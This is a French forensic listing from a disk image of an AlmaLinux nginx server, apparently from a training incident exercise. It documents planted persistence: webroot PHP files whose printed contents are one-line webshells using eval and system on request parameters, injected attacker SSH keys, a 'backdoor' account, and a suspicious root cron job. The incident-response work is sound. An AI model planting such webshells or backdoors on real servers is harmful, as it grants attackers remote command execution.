@@ -1,0 +1,157 @@
+## Listing webroot nginx et /root (copie disque Server, lecture seule) - 2026-12-30T02:03:47Z
+
+## Note : l'image Server (AlmaLinux 9.5) utilise XFS sur LVM ; TSK 4.11.1 (fls) ne prend pas en charge XFS.
+$ fls -f list   # types supportes : ext2/3/4, ntfs, fat, hfs, iso9660, apfs, ufs, raw (XFS absent)
+## Listing realise sur la copie montee en lecture seule : mount -o ro,norecovery
+
+### Image analysee
+fichier: ~/evidence/work/INC-2026-001/server/server-disk.raw (converti depuis AlmaLinux-cl2-000001.vmdk + chaine parente)
+partition 1 : /dev/loop14p1 (XFS) -> /boot ; LVM almalinux/root (XFS) -> /
+hote: AlmaLinux 9.5 ; noyau 5.14.0-503.11.1.el9_5.x86_64
+
+### Webroot : /usr/share/nginx/html
+$ ls -la --time-style=long-iso /mnt/inc-server-root/usr/share/nginx/html
+total 40
+drwxr-xr-x. 3 root root 4096 2026-12-26 22:34 .
+drwxr-xr-x. 4 root root   33 2026-11-02 20:39 ..
+-rw-r--r--. 1 root root 3806 2026-09-11 09:04 404.html
+-rw-r--r--. 1 root root 3849 2026-09-11 09:04 50x.html
+-rw-r--r--. 1 root root   32 2026-12-26 21:28 cmd.php
+-rw-r--r--. 1 root root   68 2026-12-26 22:04 eicar_test.com
+drwxr-xr-x. 2 root root   27 2026-11-02 20:39 icons
+lrwxrwxrwx. 1 root root   25 2026-09-11 09:10 index.html -> ../../testpage/index.html
+-rw-r--r--. 1 root root   41 2026-12-26 21:29 info.php
+-rw-r--r--. 1 root root   41 2026-12-26 22:34 info2.php
+-rw-r--r--. 1 root root  368 2026-09-11 09:04 nginx-logo.png
+lrwxrwxrwx. 1 root root   14 2026-09-11 09:10 poweredby.png -> nginx-logo.png
+lrwxrwxrwx. 1 root root   37 2026-09-11 09:10 system_noindex_logo.png -> ../../pixmaps/system-noindex-logo.png
+-rw-r--r--. 1 root root   54 2026-12-26 22:15 test_shell.php
+-rw-r--r--. 1 root root   54 2026-12-26 21:53 web.php
+
+### Fichiers suspects du webroot : type, taille, SHA-256
+/mnt/inc-server-root/usr/share/nginx/html/cmd.php: PHP script, ASCII text
+dac371a9c5377e996e0819955a01986b94fca3d20af99333b88291c13253b1a3  /mnt/inc-server-root/usr/share/nginx/html/cmd.php
+/mnt/inc-server-root/usr/share/nginx/html/info.php: PHP script, ASCII text
+a1bb04c91435860fb7792f753ddb5053868d9645980eb99ddd7c924648b9212f  /mnt/inc-server-root/usr/share/nginx/html/info.php
+/mnt/inc-server-root/usr/share/nginx/html/info2.php: PHP script, ASCII text
+a1bb04c91435860fb7792f753ddb5053868d9645980eb99ddd7c924648b9212f  /mnt/inc-server-root/usr/share/nginx/html/info2.php
+/mnt/inc-server-root/usr/share/nginx/html/web.php: PHP script, ASCII text
+217fb17ceef0f04c7defbb1d3769c53eff7b81d157ced2d08e814c2b71d23b30  /mnt/inc-server-root/usr/share/nginx/html/web.php
+/mnt/inc-server-root/usr/share/nginx/html/test_shell.php: PHP script, ASCII text
+217fb17ceef0f04c7defbb1d3769c53eff7b81d157ced2d08e814c2b71d23b30  /mnt/inc-server-root/usr/share/nginx/html/test_shell.php
+/mnt/inc-server-root/usr/share/nginx/html/eicar_test.com: EICAR virus test files
+275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f  /mnt/inc-server-root/usr/share/nginx/html/eicar_test.com
+
+### Contenu des fichiers PHP/webshell du webroot
+----- /usr/share/nginx/html/cmd.php -----
+<?php @eval($_REQUEST[cmd]); ?>
+
+----- /usr/share/nginx/html/info.php -----
+<?php phpinfo(); @eval($_REQUEST[c]); ?>
+
+----- /usr/share/nginx/html/info2.php -----
+<?php phpinfo(); @eval($_REQUEST[c]); ?>
+
+----- /usr/share/nginx/html/web.php -----
+<?php @eval($_REQUEST[c]); system($_REQUEST[cmd]); ?>
+
+----- /usr/share/nginx/html/test_shell.php -----
+<?php @eval($_REQUEST[c]); system($_REQUEST[cmd]); ?>
+
+
+### /root
+total 28
+dr-xr-x---.  3 root root 142 2026-12-26 02:43 .
+dr-xr-xr-x. 18 root root 256 2026-11-01 23:30 ..
+-rw-r--r--.  1 root root  18 2022-02-11 02:14 .bash_logout
+-rw-r--r--.  1 root root 141 2022-02-11 02:14 .bash_profile
+-rw-r--r--.  1 root root 429 2022-02-11 02:14 .bashrc
+-rw-r--r--.  1 root root 100 2022-02-11 02:14 .cshrc
+-rw-------.  1 root root  20 2026-11-03 01:06 .lesshst
+drwx------.  2 root root  29 2026-12-25 20:08 .ssh
+-rw-r--r--.  1 root root 129 2022-02-11 02:14 .tcshrc
+-rw-------.  1 root root 915 2026-11-01 22:46 anaconda-ks.cfg
+
+### /root/.ssh/authorized_keys
+-rw-------. 1 root root 149 2026-12-26 10:43 /mnt/inc-server-root/root/.ssh/authorized_keys
+63521cf19b0f960fdbb9970fb986c313e24adcbdec509892779c5d459aa2a718  /mnt/inc-server-root/root/.ssh/authorized_keys
+$ cat /root/.ssh/authorized_keys
+ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQC ceh_test
+ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIKaliAttackTestKeyInjectionDeSecuCorp2026 attaque@kali-ceh-blue
+
+
+### Comptes utilisateurs (UID >= 1000 ou root)
+$ awk -F: ... /etc/passwd
+root:x:0:0:root:/root:/bin/bash
+nobody:x:65534:65534:Kernel Overflow User:/:/sbin/nologin
+louki:x:1000:1000:louki:/home/louki:/bin/bash
+testuser_ceh:x:1001:1001::/home/testuser_ceh:/bin/bash
+backdoor:x:1002:1002::/home/backdoor:/bin/bash
+
+### Taches planifiees (cron)
+----- /var/spool/cron/root -----
+*/5 * * * * /tmp/test.sh
+
+----- /var/spool/cron/louki -----
+@reboot /bin/true # secucorp-test
+
+----- /etc/crontab -----
+SHELL=/bin/bash
+PATH=/sbin:/bin:/usr/sbin:/usr/bin
+MAILTO=root
+----- /etc/cron.d -----
+total 16
+drwxr-xr-x.  2 root root   21 Nov  1 22:43 .
+drwxr-xr-x. 80 root root 8192 Dec 26 11:04 ..
+-rw-r--r--.  1 root root  128 Apr  3  2024 0hourly
+
+### /home
+total 4
+drwxr-xr-x.  5 root          root            55 2026-12-26 10:43 .
+dr-xr-xr-x. 18 root          root           256 2026-11-01 23:30 ..
+drwx------.  2          1002          1002   62 2026-12-26 10:43 backdoor
+drwx------.  9 sansforensics sansforensics 4096 2026-12-18 10:49 louki
+drwx------.  2          1001          1001   62 2026-12-25 20:08 testuser_ceh
+----- /home/backdoor -----
+total 12
+drwx------. 2 1002 1002  62 2026-12-26 10:43 .
+drwxr-xr-x. 5 root root  55 2026-12-26 10:43 ..
+-rw-r--r--. 1 1002 1002  18 2024-04-30 14:14 .bash_logout
+-rw-r--r--. 1 1002 1002 141 2024-04-30 14:14 .bash_profile
+-rw-r--r--. 1 1002 1002 492 2024-04-30 14:14 .bashrc
+----- /home/louki -----
+total 52
+drwx------. 9 sansforensics sansforensics  4096 2026-12-18 10:49 .
+drwxr-xr-x. 5 root          root             55 2026-12-26 10:43 ..
+-rw-------. 1 sansforensics sansforensics 16060 2026-12-23 19:06 .bash_history
+-rw-r--r--. 1 sansforensics sansforensics    18 2024-04-30 14:14 .bash_logout
+-rw-r--r--. 1 sansforensics sansforensics   141 2024-04-30 14:14 .bash_profile
+-rw-r--r--. 1 sansforensics sansforensics   492 2024-04-30 14:14 .bashrc
+drwxr-xr-x. 3 sansforensics sansforensics    17 2026-12-18 10:42 .cache
+-rw-r--r--. 1 sansforensics sansforensics    99 2026-12-18 10:07 .gitconfig
+-rw-------. 1 sansforensics sansforensics    20 2026-12-18 10:49 .lesshst
+drwx------. 2 sansforensics sansforensics    48 2026-12-23 16:34 .ssh
+drwxr-xr-x. 2 sansforensics sansforensics    25 2026-12-08 13:43 CEH
+drwxr-xr-x. 2 sansforensics sansforensics  4096 2026-11-27 11:32 TP1_OpenSSL
+drwxr-xr-x. 5 sansforensics sansforensics  4096 2026-12-18 10:49 TP_RSA
+drwxr-xr-x. 4 sansforensics sansforensics    41 2026-11-02 22:59 pki
+drwxr-xr-x. 2 sansforensics sansforensics  4096 2026-11-02 17:34 tp-crypto
+----- /home/testuser_ceh -----
+total 12
+drwx------. 2 1001 1001  62 2026-12-25 20:08 .
+drwxr-xr-x. 5 root root  55 2026-12-26 10:43 ..
+-rw-r--r--. 1 1001 1001  18 2024-04-30 14:14 .bash_logout
+-rw-r--r--. 1 1001 1001 141 2024-04-30 14:14 .bash_profile
+-rw-r--r--. 1 1001 1001 492 2024-04-30 14:14 .bashrc
+
+### Nginx : configuration du vhost TLS
+$ cat /etc/nginx/conf.d/secure.conf
+# /etc/nginx/conf.d/secure.conf
+server {
+    listen 443 ssl;
+    server_name secure.mundiapolis.local;
+    ssl_certificate     /etc/nginx/ssl/chain.pem;
+    ssl_certificate_key /etc/nginx/ssl/serveur.key.pem;
+    root /usr/share/nginx/html;
+    index index.html;
+}
